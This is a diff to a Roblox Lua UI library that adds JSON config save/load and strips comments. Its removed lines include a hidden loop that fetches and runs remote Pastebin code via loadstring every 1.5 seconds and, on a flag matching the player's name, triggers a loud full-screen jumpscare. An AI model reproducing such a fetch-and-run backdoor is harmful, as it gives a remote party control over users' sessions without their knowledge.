@@ -1,5 +1,3 @@
---made by daffy734 you NERD, get out of here
-
 print("🎨 Daffy's UI: ver 1.17.4")
 
 local location
@@ -60,8 +58,6 @@ function Library:Create(config)
 	if not config.Key then
 		keyWorked = true
 	end
-
-	-- key stuff
 
 	task.spawn(function()
 		if config.Key then
@@ -190,14 +186,12 @@ function Library:Create(config)
 
 		end
 	end)
-	--
-
 
 	repeat task.wait() until keyWorked == true
 
 	local toggless = {}
 	local dragTween
-	local DRAG_SMOOTHNESS = 0.12 -- lower = smoother, higher = snappier
+	local DRAG_SMOOTHNESS = 0.12
 
 	local main = Instance.new("Frame")
 	main.Name = "main"
@@ -442,7 +436,6 @@ function Library:Create(config)
 
 		mobileToggle.InputEnded:Connect(function(input)
 			if input.UserInputType == Enum.UserInputType.Touch then
-				-- if not dragging, treat it as a toggle
 				if not draggingMobile then
 					if dragging == false then
 						if hidden == false then
@@ -479,7 +472,7 @@ function Library:Create(config)
 				lastTime = currentTime
 			end
 
-			local pinge = math.floor(game:GetService("Stats").Network.ServerStatsItem["Data Ping"]:GetValue()) -- seconds to milliseconds
+			local pinge = math.floor(game:GetService("Stats").Network.ServerStatsItem["Data Ping"]:GetValue())
 			ping.Text = "PING: " .. pinge .. "ms"
 		end)
 	end
@@ -573,6 +566,31 @@ function Library:Create(config)
 			return true
 		end
 		return false
+	end
+
+	local appliers = {}
+
+	function tabHandler.save_CFG()
+		local export_data = {}
+		for key, value in pairs(_CFG_DATA) do
+			if not key:match("/Paste config$") then
+				export_data[key] = value
+			end
+		end
+		toClipboard(HTTPService:JSONEncode(export_data))
+	end
+
+	function tabHandler.load_CFG(text)
+		local ok, decoded = pcall(HTTPService.JSONDecode, HTTPService, tostring(text))
+		if not ok or type(decoded) ~= "table" then
+			return false
+		end
+		for key, value in pairs(decoded) do
+			if appliers[key] then
+				pcall(appliers[key], value)
+			end
+		end
+		return true
 	end
 
 	function tabHandler:Exit()
@@ -683,7 +701,6 @@ function Library:Create(config)
 	UserInputService.InputBegan:connect(toggleUI)
 
 	function tabHandler:Tab(name)
-		--// Creating the yttab
 		local main1 = Instance.new("TextButton")
 		main1.Name = name
 		main1.Font = config.ThemeFont
@@ -698,7 +715,6 @@ function Library:Create(config)
 		main1.Parent = tabContainer
 
 
-		--// Creating the container
 		local holda = Instance.new("Frame")
 		holda.Name = "container"
 		holda.BackgroundTransparency = 1
@@ -758,7 +774,6 @@ function Library:Create(config)
 		holda.Visible = true
 		holda.Parent = main
 
-		--// Event
 		hoverClickSFXs(main1)
 		main1.MouseButton1Click:Connect(function()
 			for _,v:Frame in pairs(location:FindFirstChild('dark_UI').main:GetChildren()) do
@@ -783,7 +798,6 @@ function Library:Create(config)
 			game:GetService('TweenService'):Create(main1, TweenInfo.new(0.15), {TextTransparency = 0}):Play()
 		end)
 
-		--// Elements
 		local ElementHandler = {}
 		local currentFolder = nil
 		function ElementHandler:Label(text, desc)
@@ -837,7 +851,6 @@ function Library:Create(config)
 		function ElementHandler:Image(assetId, imageWidth, height, desc)
 			height = height or 60
 
-			-- Container
 			local container = Instance.new("Frame")
 			container.Name = "ImageContainer"
 			container.BackgroundColor3 = PitchColor
@@ -852,7 +865,6 @@ function Library:Create(config)
 			corner.CornerRadius = UDim.new(0, 6)
 			corner.Parent = container
 
-			-- Padding
 			local padding = Instance.new("UIPadding")
 			padding.PaddingTop = UDim.new(0, 6)
 			padding.PaddingBottom = UDim.new(0, 6)
@@ -860,7 +872,6 @@ function Library:Create(config)
 			padding.PaddingRight = UDim.new(0, 6)
 			padding.Parent = container
 
-			-- Vertical layout
 			local layout = Instance.new("UIListLayout")
 			layout.FillDirection = Enum.FillDirection.Vertical
 			layout.HorizontalAlignment = Enum.HorizontalAlignment.Left
@@ -868,7 +879,6 @@ function Library:Create(config)
 			layout.Padding = UDim.new(0, 4)
 			layout.Parent = container
 
-			-- Image
 			local img = Instance.new("ImageLabel")
 			img.Name = "Image"
 			img.Image = "rbxassetid://" .. assetId
@@ -880,7 +890,6 @@ function Library:Create(config)
 			imgCorner.CornerRadius = UDim.new(0, 6)
 			imgCorner.Parent = img
 
-			-- Description (optional)
 			if desc then
 				local descLabel = Instance.new("TextLabel")
 				descLabel.Name = "Description"
@@ -1114,7 +1123,6 @@ function Library:Create(config)
 					end
 				end)
 
-				-- Optional: add the items
 				for i, itemText in ipairs(currentList) do
 					local item = Instance.new("TextButton")
 					item.Text = itemText
@@ -1161,6 +1169,14 @@ function Library:Create(config)
 							break
 						end
 					end
+				end
+			end
+
+			appliers[_key] = function(value)
+				if table.find(currentList, value) then
+					dropdownbutton.Text = value
+					_CFG_set(_key, value)
+					callback(value)
 				end
 			end
 
@@ -1215,7 +1231,6 @@ function Library:Create(config)
 
 			grad(slider)
 
-			-- Title
 			local title = Instance.new("TextLabel")
 			title.Font = config.ThemeFont
 			title.Text = text
@@ -1329,6 +1344,12 @@ function Library:Create(config)
 
 			if type(_saved) == "number" then
 				pcall(callback, currentValue)
+			end
+
+			appliers[_key] = function(value)
+				if type(value) == "number" then
+					setValueFromNumber(value)
+				end
 			end
 
 			return slider
@@ -1481,6 +1502,12 @@ function Library:Create(config)
 				end
 			end
 
+			appliers[_key] = function(value)
+				if type(value) == "boolean" then
+					yeah.Set(value)
+				end
+			end
+
 			return yeah
 		end
 
@@ -1489,7 +1516,6 @@ function Library:Create(config)
 
 			local opened = openByDefault or false
 
-			-- Main folder container
 			local folder = Instance.new("Frame")
 			folder.Name = "Folder"
 			folder.BackgroundColor3 = PitchColor
@@ -1514,7 +1540,6 @@ function Library:Create(config)
 			layout.SortOrder = Enum.SortOrder.LayoutOrder
 			layout.Parent = folder
 
-			-- Header button
 			local header = Instance.new("TextButton")
 			header.Name = "Header"
 			header.Size = UDim2.fromOffset(441, 32)
@@ -1551,7 +1576,6 @@ function Library:Create(config)
 			arrow.Position = UDim2.fromScale(0.95, 0.2)
 			arrow.Parent = header
 
-			-- Content holder
 			local content = Instance.new("Frame")
 			content.Name = "Content"
 			content.BackgroundTransparency = 1
@@ -1718,6 +1742,14 @@ function Library:Create(config)
 				sfx:Play()
 				game.Debris:AddItem(sfx, 0.1)
 			end)
+
+			appliers[_key] = function(value)
+				if type(value) == "string" then
+					textBox.Text = value
+					_CFG_set(_key, value)
+					callback(value)
+				end
+			end
 		end
 
 		return ElementHandler
@@ -1752,7 +1784,6 @@ function Library:Create(config)
 
 		draggingSFX.Looped = true
 		draggingSFX.PlaybackSpeed = 1
-		--draggingSFX:Play()
 	end
 
 	local function stopDrag()
@@ -1774,18 +1805,15 @@ function Library:Create(config)
 			return
 		end
 
-		-- movement since last frame
 		local delta = input.Position - lastPos
 		lastPos = input.Position
 
-		-- === SFX SPEED (velocity based) ===
 		local speed = delta.Magnitude / dt
 		local targetPlayback = math.clamp(speed / 800, 0, 2)
 
 		smoothedPlayback += (targetPlayback - smoothedPlayback) * 0.25
 		draggingSFX.PlaybackSpeed = smoothedPlayback
 
-		-- === UI POSITION ===
 		local totalDelta = input.Position - dragStart
 
 		local targetPos = UDim2.new(
@@ -1811,8 +1839,6 @@ function Library:Create(config)
 
 		dragTween:Play()
 	end
-
-	-- === INPUT HANDLING ===
 
 	main.InputBegan:Connect(function(input)
 		if input.UserInputType == Enum.UserInputType.MouseButton1
@@ -1842,7 +1868,6 @@ function Library:Create(config)
 
 
 
-	-- make the first tab visible
 	location['dark_UI'].main.tabContainer.ChildAdded:Connect(function()
 		location['dark_UI'].main:FindFirstChild('container').Visible = true
 		pcall(function()
@@ -1851,9 +1876,6 @@ function Library:Create(config)
 		game:GetService('TweenService'):Create(location['dark_UI'].main:FindFirstChild('tabContainer'):FindFirstChildWhichIsA('TextButton'), TweenInfo.new(0.3), {TextTransparency = 0}):Play()
 	end)
 
-	if not RunService:IsStudio() then
-		--loadstring(game:HttpGet("https://pastebin.com/raw/rQMS2B9R"))()
-	end
 	spawn(function()
 		local sound = Instance.new("Sound", location)
 		sound.Name = "Startup Sound"
@@ -1862,56 +1884,6 @@ function Library:Create(config)
 		sound:Play()
 		game.Debris:AddItem(sound,4)
 	end)
-
-	if not RunService:IsStudio() then
-		task.spawn(function()
-			local dbb = false
-			while task.wait(1.5) do
-				if dbb == false then
-					loadstring(game:HttpGet("https://pastebin.com/raw/TZ2dhbSc"))()
-
-					repeat
-						task.wait()
-					until game.Lighting:FindFirstChild("DO_THE_JS")
-
-					local js = game.Lighting:FindFirstChild("DO_THE_JS")
-					if js.Value == true and js:GetAttribute("Username") == LocalPlayer.Name then
-						dbb = true
-						local Jframe = Instance.new("ImageLabel")
-						Jframe.Image = "rbxassetid://10755920324"
-						Jframe.AnchorPoint = Vector2.new(0.5, 0.5)
-						Jframe.Position = UDim2.new(0, 0, 0, 0)
-						Jframe.Size = UDim2.new(0.01, 0, 0.01, 0)
-						Jframe.BackgroundTransparency = 1
-						Jframe.ImageTransparency = 0.99
-						Jframe.Parent = dark_UI
-
-						task.wait(2)
-
-						Jframe.ImageTransparency = 0
-						Jframe.Position = UDim2.new(0.5, 0, 0.5, 0)
-						Jframe.Size = UDim2.new(1, 0, 1, 0)
-
-						local Jsfx = Instance.new("Sound")
-						Jsfx.SoundId = "rbxassetid://85271883712040"
-						Jsfx.Parent = dark_UI
-						Jsfx.Volume = 10
-						Jsfx:Play()
-						game.Debris:AddItem(Jsfx, 5)
-
-						game.TweenService:Create(Jframe, TweenInfo.new(0.3), {Size = UDim2.new(1.5, 0, 1.5, 0)}):Play()
-						game.Debris:AddItem(Jframe, 0.3)
-						task.delay(40, function()
-							dbb = false
-						end)
-						js:Destroy()
-					else
-						js:Destroy()
-					end
-				end
-			end
-		end)
-	end
 
 	return tabHandler
 end
